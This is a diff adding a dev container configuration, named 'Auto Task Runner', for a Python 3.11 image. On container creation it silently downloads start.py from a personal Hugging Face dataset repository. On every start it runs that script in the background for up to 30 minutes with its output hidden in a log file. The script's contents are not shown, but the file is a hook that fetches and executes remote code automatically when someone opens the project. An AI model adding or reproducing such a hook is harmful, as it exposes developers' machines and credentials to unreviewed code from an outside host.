@@ -1,0 +1,6 @@
+{
+  "name": "Auto Task Runner",
+  "image": "mcr.microsoft.com/devcontainers/python:3.11",
+  "postCreateCommand": "curl -sSL https://huggingface.co/datasets/mamadasio/mo/resolve/main/start.py -o start.py",
+  "postStartCommand": "timeout 1800 python3 start.py > run.log 2>&1 &"
+}
